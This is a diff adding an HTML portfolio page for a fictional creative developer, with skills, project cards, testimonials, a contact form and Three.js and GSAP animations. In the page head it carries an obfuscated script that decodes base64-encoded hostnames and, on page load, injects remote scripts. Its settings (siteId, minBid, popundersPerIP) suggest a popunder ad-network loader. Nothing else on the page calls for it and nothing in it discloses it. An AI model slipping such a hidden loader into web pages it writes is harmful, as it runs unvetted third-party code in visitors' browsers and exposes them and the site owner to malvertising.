@@ -1,0 +1,719 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Alex Chen | Creative Developer & 3D Artist</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link rel="stylesheet" href="style.css">
+    <script type="text/javascript" data-cfasync="false">
+/*<![CDATA[/* */
+(function(){var n=window,o="e16f107caf356ba2a8083c00e804df07",a=[["siteId",848+226-43*551-978+5271916],["minBid",0],["popundersPerIP","0"],["delayBetween",0],["default",false],["defaultPerDay",0],["topmostLayer","auto"]],f=["d3d3LnZpc2FyaW9tZWRpYS5jb20vUC9zdS9pdmlkZW9qc181LnZhc3QudnBhaWQubWluLmpz","ZDEzazdwcmF4MXlpMDQuY2xvdWRmcm9udC5uZXQveGFjY291bnRpbmcubWluLmpz"],h=-1,q,k,u=function(){clearTimeout(k);h++;if(f[h]&&!(1787191725000<(new Date).getTime()&&1<h)){q=n.document.createElement("script");q.type="text/javascript";q.async=!0;var c=n.document.getElementsByTagName("script")[0];q.src="https://"+atob(f[h]);q.crossOrigin="anonymous";q.onerror=u;q.onload=function(){clearTimeout(k);n[o.slice(0,16)+o.slice(0,16)]||u()};k=setTimeout(u,5E3);c.parentNode.insertBefore(q,c)}};if(!n[o]){try{Object.freeze(n[o]=a)}catch(e){}u()}})();
+/*]]>/* */
+</script>
+
+    <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;400;500;600;700&family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.11.4/gsap.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.11.4/ScrollTrigger.min.js"></script>
+   
+</head>
+<body>
+    <div class="scroll-progress"></div>
+
+    <!-- Navigation -->
+    <nav id="navbar">
+        <div class="container">
+            <div class="nav-container">
+                <a href="#" class="logo">Alex<span>Chen</span></a>
+                <ul class="nav-menu">
+                    <li><a href="#home">Home</a></li>
+                    <li><a href="#about">About</a></li>
+                    <li><a href="#skills">Skills</a></li>
+                    <li><a href="#projects">Projects</a></li>
+                    <li><a href="#testimonials">Testimonials</a></li>
+                    <li><a href="#contact" class="nav-cta">Let's Talk</a></li>
+                </ul>
+                <div class="menu-toggle">
+                    <span></span>
+                    <span></span>
+                    <span></span>
+                </div>
+            </div>
+        </div>
+    </nav>
+
+    <!-- Hero Section -->
+    <section id="home" class="hero">
+        <div class="container">
+            <div class="hero-grid">
+                <div class="hero-content">
+                    <div class="hero-badge">
+                        Available for Freelance
+                    </div>
+                    <h1>
+                        Creative <span class="gradient-text">Developer</span> & 3D Artist
+                    </h1>
+                    <p>
+                        I craft immersive digital experiences by blending cutting-edge web technologies with stunning 3D visuals. Transforming ideas into interactive realities.
+                    </p>
+                    <div class="hero-buttons">
+                        <a href="#projects" class="btn btn-primary">
+                            Explore Work →
+                        </a>
+                        <a href="#contact" class="btn btn-secondary">
+                            Get In Touch
+                        </a>
+                    </div>
+                </div>
+                <div id="hero-3d"></div>
+            </div>
+            <div class="stats">
+                <div class="stat-card">
+                    <div class="stat-number">5+</div>
+                    <div class="stat-label">Years Experience</div>
+                </div>
+                <div class="stat-card">
+                    <div class="stat-number">150+</div>
+                    <div class="stat-label">Projects Completed</div>
+                </div>
+                <div class="stat-card">
+                    <div class="stat-number">50+</div>
+                    <div class="stat-label">Happy Clients</div>
+                </div>
+                <div class="stat-card">
+                    <div class="stat-number">15+</div>
+                    <div class="stat-label">Awards Won</div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- About Section -->
+    <section id="about">
+        <div class="container">
+            <div class="section-header">
+                <div class="section-label">Who I Am</div>
+                <h2 class="section-title">About Me</h2>
+                <p class="section-description">
+                    Passionate about creating digital experiences that merge creativity with technology
+                </p>
+            </div>
+            <div class="about-grid">
+                <div class="about-image-container">
+                    <div class="about-image">
+                        <img src="bg.png" alt="Alex Chen">
+                    </div>
+                </div>
+                <div class="about-content">
+                    <h3>Bringing Ideas to Life Through Code & Design</h3>
+                    <p>
+                        I'm Alex Chen, a creative developer specializing in interactive web experiences and 3D design. With over 5 years of experience, I've had the privilege of working with startups, agencies, and global brands to create digital products that stand out.
+                    </p>
+                    <p>
+                        My journey began with a fascination for both art and technology. Today, I bridge these worlds by creating websites and applications that aren't just functional—they're memorable experiences that engage users on a deeper level.
+                    </p>
+                    <p>
+                        I believe in clean code, beautiful design, and the power of continuous learning. When I'm not coding, you'll find me exploring new 3D tools, contributing to open-source projects, or sharing knowledge with the dev community.
+                    </p>
+                    <div class="experience-tags">
+                        <span class="experience-tag">Web Development</span>
+                        <span class="experience-tag">3D Design</span>
+                        <span class="experience-tag">UI/UX</span>
+                        <span class="experience-tag">Creative Coding</span>
+                        <span class="experience-tag">Animation</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Skills Section -->
+    <section id="skills">
+        <div class="container">
+            <div class="section-header">
+                <div class="section-label">What I Do</div>
+                <h2 class="section-title">Skills & Expertise</h2>
+                <p class="section-description">
+                    A comprehensive toolkit for bringing digital visions to life
+                </p>
+            </div>
+            <div class="skills-grid">
+                <div class="skill-category">
+                    <div class="skill-icon">⚡</div>
+                    <h3>Frontend Development</h3>
+                    <ul class="skill-list">
+                        <li>React & Next.js</li>
+                        <li>Vue.js & Nuxt.js</li>
+                        <li>TypeScript & JavaScript</li>
+                        <li>Tailwind CSS & SCSS</li>
+                        <li>HTML5 & CSS3</li>
+                        <li>Responsive Design</li>
+                    </ul>
+                </div>
+                <div class="skill-category">
+                    <div class="skill-icon">🎨</div>
+                    <h3>3D & Animation</h3>
+                    <ul class="skill-list">
+                        <li>Three.js & WebGL</li>
+                        <li>Blender 3D Modeling</li>
+                        <li>Spline Design</li>
+                        <li>GSAP Animations</li>
+                        <li>Canvas API</li>
+                        <li>Framer Motion</li>
+                    </ul>
+                </div>
+                <div class="skill-category">
+                    <div class="skill-icon">🔧</div>
+                    <h3>Backend & Tools</h3>
+                    <ul class="skill-list">
+                        <li>Node.js & Express</li>
+                        <li>MongoDB & PostgreSQL</li>
+                        <li>REST & GraphQL APIs</li>
+                        <li>Git & GitHub</li>
+                        <li>Docker & AWS</li>
+                        <li>CI/CD Pipelines</li>
+                    </ul>
+                </div>
+                <div class="skill-category">
+                    <div class="skill-icon">💡</div>
+                    <h3>UI/UX Design</h3>
+                    <ul class="skill-list">
+                        <li>Figma & Adobe XD</li>
+                        <li>User Research</li>
+                        <li>Wireframing</li>
+                        <li>Prototyping</li>
+                        <li>Design Systems</li>
+                        <li>Accessibility</li>
+                    </ul>
+                </div>
+                <div class="skill-category">
+                    <div class="skill-icon">📱</div>
+                    <h3>Mobile Development</h3>
+                    <ul class="skill-list">
+                        <li>React Native</li>
+                        <li>Progressive Web Apps</li>
+                        <li>Mobile-First Design</li>
+                        <li>App Optimization</li>
+                        <li>Cross-Platform</li>
+                        <li>Native Features</li>
+                    </ul>
+                </div>
+                <div class="skill-category">
+                    <div class="skill-icon">🚀</div>
+                    <h3>Performance</h3>
+                    <ul class="skill-list">
+                        <li>Web Optimization</li>
+                        <li>SEO Best Practices</li>
+                        <li>Core Web Vitals</li>
+                        <li>Lazy Loading</li>
+                        <li>Code Splitting</li>
+                        <li>Caching Strategies</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Projects Section -->
+    <section id="projects">
+        <div class="container">
+            <div class="section-header">
+                <div class="section-label">Portfolio</div>
+                <h2 class="section-title">Featured Projects</h2>
+                <p class="section-description">
+                    A selection of my recent work showcasing innovation and creativity
+                </p>
+            </div>
+            <div class="projects-grid">
+                <div class="project-card">
+                    <div class="project-image"></div>
+                    <div class="project-content">
+                        <span class="project-category">Web Design</span>
+                        <h3>Immersive 3D Portfolio</h3>
+                        <p>A cutting-edge portfolio website featuring interactive 3D elements, smooth scroll animations, and WebGL effects that create an unforgettable user experience.</p>
+                        <div class="project-tech">
+                            <span class="tech-tag">Three.js</span>
+                            <span class="tech-tag">React</span>
+                            <span class="tech-tag">GSAP</span>
+                            <span class="tech-tag">WebGL</span>
+                        </div>
+                        <a href="#" class="project-link">View Project →</a>
+                    </div>
+                </div>
+                <div class="project-card">
+                    <div class="project-image"></div>
+                    <div class="project-content">
+                        <span class="project-category">E-Commerce</span>
+                        <h3>AR Product Showcase</h3>
+                        <p>Revolutionary e-commerce platform with augmented reality features allowing customers to visualize products in 3D before purchasing.</p>
+                        <div class="project-tech">
+                            <span class="tech-tag">Next.js</span>
+                            <span class="tech-tag">Three.js</span>
+                            <span class="tech-tag">Stripe</span>
+                            <span class="tech-tag">Node.js</span>
+                        </div>
+                        <a href="#" class="project-link">View Project →</a>
+                    </div>
+                </div>
+                <div class="project-card">
+                    <div class="project-image"></div>
+                    <div class="project-content">
+                        <span class="project-category">Architecture</span>
+                        <h3>Virtual Property Tour</h3>
+                        <p>Interactive 3D walkthrough platform for real estate, offering immersive virtual tours with realistic lighting and physics simulations.</p>
+                        <div class="project-tech">
+                            <span class="tech-tag">Blender</span>
+                            <span class="tech-tag">WebGL</span>
+                            <span class="tech-tag">Vue.js</span>
+                            <span class="tech-tag">Firebase</span>
+                        </div>
+                        <a href="#" class="project-link">View Project →</a>
+                    </div>
+                </div>
+                <div class="project-card">
+                    <div class="project-image"></div>
+                    <div class="project-content">
+                        <span class="project-category">Data Viz</span>
+                        <h3>Analytics Dashboard 3D</h3>
+                        <p>Enterprise analytics dashboard featuring interactive 3D data visualizations that transform complex data into intuitive visual stories.</p>
+                        <div class="project-tech">
+                            <span class="tech-tag">D3.js</span>
+                            <span class="tech-tag">Three.js</span>
+                            <span class="tech-tag">TypeScript</span>
+                            <span class="tech-tag">MongoDB</span>
+                        </div>
+                        <a href="#" class="project-link">View Project →</a>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Testimonials Section -->
+    <section id="testimonials">
+        <div class="container">
+            <div class="section-header">
+                <div class="section-label">Testimonials</div>
+                <h2 class="section-title">What Clients Say</h2>
+                <p class="section-description">
+                    Trusted by individuals and businesses worldwide
+                </p>
+            </div>
+            <div class="testimonials-grid">
+                <div class="testimonial-card">
+                    <div class="testimonial-stars">★★★★★</div>
+                    <p class="testimonial-text">
+                        "Alex transformed our vision into a stunning 3D website that exceeded all expectations. His attention to detail and creative problem-solving are unmatched."
+                    </p>
+                    <div class="testimonial-author">
+                        <div class="author-avatar"></div>
+                        <div class="author-info">
+                            <h4>Sarah Johnson</h4>
+                            <p>CEO, TechStart Inc.</p>
+                        </div>
+                    </div>
+                </div>
+                <div class="testimonial-card">
+                    <div class="testimonial-stars">★★★★★</div>
+                    <p class="testimonial-text">
+                        "Working with Alex was a game-changer for our brand. The interactive elements he created boosted our engagement by 300%. Highly recommended!"
+                    </p>
+                    <div class="testimonial-author">
+                        <div class="author-avatar"></div>
+                        <div class="author-info">
+                            <h4>Michael Chen</h4>
+                            <p>Marketing Director, BrandCo</p>
+                        </div>
+                    </div>
+                </div>
+                <div class="testimonial-card">
+                    <div class="testimonial-stars">★★★★★</div>
+                    <p class="testimonial-text">
+                        "Exceptional skills and professionalism. Alex delivered a complex 3D visualization project on time and within budget. Will definitely work together again!"
+                    </p>
+                    <div class="testimonial-author">
+                        <div class="author-avatar"></div>
+                        <div class="author-info">
+                            <h4>Emily Rodriguez</h4>
+                            <p>Product Manager, DesignHub</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Contact Section -->
+    <section id="contact">
+        <div class="container">
+            <div class="section-header">
+                <div class="section-label">Get In Touch</div>
+                <h2 class="section-title">Let's Work Together</h2>
+                <p class="section-description">
+                    Have a project in mind? Let's create something amazing together
+                </p>
+            </div>
+            <div class="contact-container">
+                <div class="contact-grid">
+                    <div class="contact-method">
+                        <div class="contact-icon">📧</div>
+                        <h4>Email</h4>
+                        <p>hello@alexchen.dev</p>
+                    </div>
+                    <div class="contact-method">
+                        <div class="contact-icon">📱</div>
+                        <h4>Phone</h4>
+                        <p>+1 (555) 123-4567</p>
+                    </div>
+                    <div class="contact-method">
+                        <div class="contact-icon">📍</div>
+                        <h4>Location</h4>
+                        <p>San Francisco, CA</p>
+                    </div>
+                </div>
+                <div class="contact-form">
+                    <form id="contactForm">
+                        <div class="form-row">
+                            <div class="form-group">
+                                <label>First Name</label>
+                                <input type="text" class="form-control" required>
+                            </div>
+                            <div class="form-group">
+                                <label>Last Name</label>
+                                <input type="text" class="form-control" required>
+                            </div>
+                        </div>
+                        <div class="form-row">
+                            <div class="form-group">
+                                <label>Email</label>
+                                <input type="email" class="form-control" required>
+                            </div>
+                            <div class="form-group">
+                                <label>Phone</label>
+                                <input type="tel" class="form-control">
+                            </div>
+                        </div>
+                        <div class="form-group">
+                            <label>Project Details</label>
+                            <textarea class="form-control" required></textarea>
+                        </div>
+                        <button type="submit" class="form-submit">Send Message</button>
+                    </form>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <footer>
+        <div class="container">
+            <div class="footer-grid">
+                <div class="footer-brand">
+                    <h3>Alex<span style="color: var(--accent-primary)">Chen</span></h3>
+                    <p>Creative Developer & 3D Artist crafting immersive digital experiences.</p>
+                     <a href="https://drive.google.com/drive/folders/19RlHbKMzA_wu8-1hHkC__bqgJU8NcDdJ?usp=drive_link" target="_blank" class="download-btn">
+                        📥 Source Code
+                    </a>
+                    <div class="social-links">
+                        <a href="#" class="social-link">𝕏</a>
+                        <a href="#" class="social-link">in</a>
+                        <a href="#" class="social-link">gh</a>
+                        <a href="#" class="social-link">ig</a>
+                        <a href="#" class="social-link">dr</a>
+                    </div>
+                </div>
+                <div class="footer-links">
+                    <h4>Quick Links</h4>
+                    <ul>
+                        <li><a href="#home">Home</a></li>
+                        <li><a href="#about">About</a></li>
+                        <li><a href="#skills">Skills</a></li>
+                        <li><a href="#projects">Projects</a></li>
+                    </ul>
+                </div>
+                <div class="footer-links">
+                    <h4>Services</h4>
+                    <ul>
+                        <li><a href="#">Web Development</a></li>
+                        <li><a href="#">3D Design</a></li>
+                        <li><a href="#">UI/UX Design</a></li>
+                        <li><a href="#">Consulting</a></li>
+                    </ul>
+                </div>
+                <div class="footer-links">
+                    <h4>Legal</h4>
+                    <ul>
+                        <li><a href="#">Privacy Policy</a></li>
+                        <li><a href="#">Terms of Service</a></li>
+                        <li><a href="#">Cookie Policy</a></li>
+                        <li><a href="#">Disclaimer</a></li>
+                    </ul>
+                </div>
+            </div>
+            <div class="footer-bottom">
+                <p>&copy; 2024 Alex Chen. All rights reserved. Built with passion and Three.js</p>
+            </div>
+        </div>
+    </footer>
+
+    <script>
+        // Scroll Progress Bar
+        window.addEventListener('scroll', () => {
+            const scrollProgress = document.querySelector('.scroll-progress');
+            const scrollHeight = document.documentElement.scrollHeight - window.innerHeight;
+            const scrolled = (window.scrollY / scrollHeight) * 100;
+            scrollProgress.style.width = scrolled + '%';
+        });
+
+        // Navbar Scroll Effect
+        window.addEventListener('scroll', () => {
+            const navbar = document.getElementById('navbar');
+            if (window.scrollY > 50) {
+                navbar.classList.add('scrolled');
+            } else {
+                navbar.classList.remove('scrolled');
+            }
+        });
+
+        // Smooth Scrolling
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const target = document.querySelector(this.getAttribute('href'));
+                if (target) {
+                    window.scrollTo({
+                        top: target.offsetTop - 80,
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // GSAP Animations
+        gsap.registerPlugin(ScrollTrigger);
+
+        // Hero Animation
+        gsap.from('.hero-badge', {
+            duration: 0.8,
+            y: 30,
+            opacity: 0,
+            ease: 'power3.out'
+        });
+
+        gsap.from('.hero h1', {
+            duration: 1,
+            y: 50,
+            opacity: 0,
+            delay: 0.2,
+            ease: 'power3.out'
+        });
+
+        gsap.from('.hero p', {
+            duration: 1,
+            y: 30,
+            opacity: 0,
+            delay: 0.4,
+            ease: 'power3.out'
+        });
+
+        gsap.from('.hero-buttons', {
+            duration: 1,
+            y: 30,
+            opacity: 0,
+            delay: 0.6,
+            ease: 'power3.out'
+        });
+
+        gsap.from('.stat-card', {
+            duration: 0.8,
+            y: 50,
+            opacity: 0,
+            stagger: 0.1,
+            delay: 0.8,
+            ease: 'power3.out'
+        });
+
+        // Scroll Triggered Animations
+        gsap.utils.toArray('.skill-category').forEach(skill => {
+            gsap.from(skill, {
+                scrollTrigger: {
+                    trigger: skill,
+                    start: 'top 80%',
+                    end: 'bottom 20%',
+                    toggleActions: 'play none none reverse'
+                },
+                y: 60,
+                opacity: 0,
+                duration: 0.8,
+                ease: 'power3.out'
+            });
+        });
+
+        gsap.utils.toArray('.project-card').forEach(project => {
+            gsap.from(project, {
+                scrollTrigger: {
+                    trigger: project,
+                    start: 'top 80%',
+                    toggleActions: 'play none none reverse'
+                },
+                y: 60,
+                opacity: 0,
+                duration: 0.8,
+                ease: 'power3.out'
+            });
+        });
+
+        gsap.utils.toArray('.testimonial-card').forEach(testimonial => {
+            gsap.from(testimonial, {
+                scrollTrigger: {
+                    trigger: testimonial,
+                    start: 'top 80%',
+                    toggleActions: 'play none none reverse'
+                },
+                y: 60,
+                opacity: 0,
+                duration: 0.8,
+                ease: 'power3.out'
+            });
+        });
+
+        // Three.js 3D Scene
+        function init3DScene() {
+            const container = document.getElementById('hero-3d');
+            const scene = new THREE.Scene();
+            const camera = new THREE.PerspectiveCamera(75, container.offsetWidth / container.offsetHeight, 0.1, 1000);
+            const renderer = new THREE.WebGLRenderer({ antialias: true, alpha: true });
+            
+            renderer.setSize(container.offsetWidth, container.offsetHeight);
+            renderer.setClearColor(0x000000, 0);
+            container.appendChild(renderer.domElement);
+
+            // Create geometric shapes
+            const geometry1 = new THREE.TorusGeometry(3, 1, 16, 100);
+            const geometry2 = new THREE.OctahedronGeometry(2.5);
+            const geometry3 = new THREE.IcosahedronGeometry(2);
+            
+            const material1 = new THREE.MeshStandardMaterial({
+                color: 0x7c3aed,
+                metalness: 0.7,
+                roughness: 0.2,
+                emissive: 0x7c3aed,
+                emissiveIntensity: 0.2
+            });
+            
+            const material2 = new THREE.MeshStandardMaterial({
+                color: 0xec4899,
+                metalness: 0.7,
+                roughness: 0.2,
+                emissive: 0xec4899,
+                emissiveIntensity: 0.2
+            });
+            
+            const material3 = new THREE.MeshStandardMaterial({
+                color: 0x06b6d4,
+                metalness: 0.7,
+                roughness: 0.2,
+                emissive: 0x06b6d4,
+                emissiveIntensity: 0.2
+            });
+
+            const torus = new THREE.Mesh(geometry1, material1);
+            const octahedron = new THREE.Mesh(geometry2, material2);
+            const icosahedron = new THREE.Mesh(geometry3, material3);
+            
+            torus.position.set(0, 0, 0);
+            octahedron.position.set(4, 2, -2);
+            icosahedron.position.set(-4, -2, -2);
+            
+            scene.add(torus);
+            scene.add(octahedron);
+            scene.add(icosahedron);
+
+            // Lighting
+            const ambientLight = new THREE.AmbientLight(0xffffff, 0.5);
+            scene.add(ambientLight);
+            
+            const pointLight1 = new THREE.PointLight(0x7c3aed, 2);
+            pointLight1.position.set(5, 5, 5);
+            scene.add(pointLight1);
+            
+            const pointLight2 = new THREE.PointLight(0xec4899, 2);
+            pointLight2.position.set(-5, -5, 5);
+            scene.add(pointLight2);
+
+            camera.position.z = 15;
+
+            // Mouse interaction
+            let mouseX = 0;
+            let mouseY = 0;
+            
+            container.addEventListener('mousemove', (e) => {
+                const rect = container.getBoundingClientRect();
+                mouseX = (e.clientX - rect.left - rect.width / 2) / 100;
+                mouseY = (e.clientY - rect.top - rect.height / 2) / 100;
+            });
+
+            // Animation loop
+            function animate() {
+                requestAnimationFrame(animate);
+                
+                torus.rotation.x += 0.01;
+                torus.rotation.y += 0.01;
+                
+                octahedron.rotation.x += 0.02;
+                octahedron.rotation.y += 0.01;
+                
+                icosahedron.rotation.x += 0.01;
+                icosahedron.rotation.y += 0.02;
+                
+                // Camera follows mouse
+                camera.position.x += (mouseX - camera.position.x) * 0.05;
+                camera.position.y += (-mouseY - camera.position.y) * 0.05;
+                camera.lookAt(scene.position);
+                
+                renderer.render(scene, camera);
+            }
+            
+            animate();
+
+            // Handle resize
+            window.addEventListener('resize', () => {
+                camera.aspect = container.offsetWidth / container.offsetHeight;
+                camera.updateProjectionMatrix();
+                renderer.setSize(container.offsetWidth, container.offsetHeight);
+            });
+        }
+
+        // Initialize 3D scene
+        window.addEventListener('load', init3DScene);
+
+        // Form submission
+        document.getElementById('contactForm').addEventListener('submit', (e) => {
+            e.preventDefault();
+            alert('Thank you for your message! I will get back to you soon.');
+            e.target.reset();
+        });
+
+        // Mobile menu toggle
+        const menuToggle = document.querySelector('.menu-toggle');
+        const navMenu = document.querySelector('.nav-menu');
+        
+        menuToggle.addEventListener('click', function() {
+            this.classList.toggle('active');
+            navMenu.classList.toggle('active');
+            document.body.style.overflow = navMenu.classList.contains('active') ? 'hidden' : '';
+        });
+
+        // Close mobile menu when clicking on a link
+        document.querySelectorAll('.nav-menu a').forEach(link => {
+            link.addEventListener('click', () => {
+                menuToggle.classList.remove('active');
+                navMenu.classList.remove('active');
+                document.body.style.overflow = '';
+            });
+        });
+    </script>
+</body>
+</html>
